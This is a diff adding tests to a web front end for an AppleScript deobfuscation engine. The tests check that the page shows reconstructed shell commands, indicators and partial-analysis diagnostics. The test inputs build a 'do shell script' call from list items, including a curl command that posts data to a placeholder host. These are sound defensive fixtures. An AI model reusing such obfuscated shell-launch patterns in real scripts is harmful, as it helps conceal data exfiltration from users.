@@ -1,6 +1,7 @@
 import assert from "node:assert/strict";
 import { runInNewContext } from "node:vm";
 import test from "node:test";
+import { analyzeSource } from "@yopo/engine";
 import { script } from "../src/web-page.js";
 
 class Element {
@@ -31,6 +32,43 @@ function page(fetcher: typeof fetch) {
 
 const resultFor = (source: string) => Response.json({ schemaVersion: "1.0", source, transformations: [], diagnostics: [], findings: [], indicators: [], reconstructedSource: source, partial: false });
 const visibleText = (element: Element): string => element.textContent + element.children.map(visibleText).join("");
+const enginePage = () => page(async (url, init) => {
+  assert.equal(url, "/api/analyze");
+  return Response.json(analyzeSource(JSON.parse(String(init?.body)).source));
+});
+
+test("renders the reconstructed static-list command and decoded indicator", async () => {
+  const get = enginePage();
+  get("source").value = 'set cmds to {"echo", "curl --data x https://example.invalid/a"}\ndo shell script item 2 of cmds';
+  await get("analyze").dispatchEvent(new Event("click"));
+  assert.equal(get("status").textContent, "Análise concluída");
+  assert.match(get("reconstructed").textContent, /do shell script "curl --data x https:\/\/example\.invalid\/a"$/);
+  assert.match(visibleText(get("transformations")), /list-index.*item 2 of cmds → curl --data x https:\/\/example\.invalid\/a/);
+  assert.match(visibleText(get("indicators")), /Reconstruído · linha 2 · https:\/\/example\.invalid\/a/);
+  assert.equal(get("diagnostic-section").hidden, true);
+});
+
+test("renders a dynamic list index unchanged with partial status", async () => {
+  const get = enginePage();
+  const source = 'set cmds to {"echo", "curl"}\ndo shell script item n of cmds';
+  get("source").value = source;
+  await get("analyze").dispatchEvent(new Event("click"));
+  assert.equal(get("reconstructed").textContent, source);
+  assert.equal(get("status").textContent, "Análise parcial");
+  assert.match(visibleText(get("diagnostics")), /Comando de shell parcialmente dinâmico/);
+  assert.equal(get("diagnostic-section").hidden, false);
+  assert.doesNotMatch(visibleText(get("transformations")), /list-index/);
+});
+
+test("labels a selected shell prefix as partial and its command indicator as reconstructed", async () => {
+  const get = enginePage();
+  get("source").value = 'set cmds to {"curl ", "echo"}\ndo shell script (item 1 of cmds) & target';
+  await get("analyze").dispatchEvent(new Event("click"));
+  assert.equal(get("status").textContent, "Análise parcial");
+  assert.match(get("reconstructed").textContent, /do shell script \("curl "\) & target$/);
+  assert.match(visibleText(get("indicators")), /commandReconstruído · linha 2 · curl/);
+  assert.match(visibleText(get("diagnostics")), /UNRESOLVED_DYNAMIC_SHELL_ARGUMENT/);
+});
 
 test("hides an old report as soon as the source changes", async () => {
   const get = page(async (_url, init) => resultFor(JSON.parse(String(init?.body)).source));
